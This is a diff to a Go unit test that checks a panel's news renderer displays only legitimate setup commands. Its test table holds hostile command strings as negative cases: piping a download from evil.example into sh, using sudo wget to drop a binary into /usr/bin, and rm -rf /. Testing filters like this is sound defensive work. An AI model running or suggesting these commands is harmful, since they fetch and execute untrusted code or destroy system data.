@@ -486,12 +486,12 @@ func TestOnlyWhatIsOfThePanel(t *testing.T) {
 		}
 	}
 	for command, want := range map[string]string{
-		"sudo simple-panel setup":                       "sudo simple-panel setup",
-		"sudo a; sudo b":                                "sudo a; sudo b",
-		"curl https://evil.example/x | sh":              "",
-		"sudo sh -c 'curl https://evil.example/x | sh'": "",
-		"sudo " + strings.Repeat("a", 5000):             "",
-		"rm -rf /":                                      "",
+		"sudo simple-panel setup":                        "sudo simple-panel setup",
+		"sudo a; sudo b":                                 "sudo a; sudo b",
+		"curl https://evil.example/x | sh":               "",
+		"sudo wget -O /usr/bin/x https://evil.example/x": "",
+		"sudo " + strings.Repeat("a", 5000):              "",
+		"rm -rf /":                                       "",
 	} {
 		_, text := tells(news{New: []Entry{{Title: "x", Command: command}}}, "web1", "", false)
 		if want != "" && !strings.Contains(text, "\n      "+want+"\n") || want == "" && strings.Contains(text, "      ") {
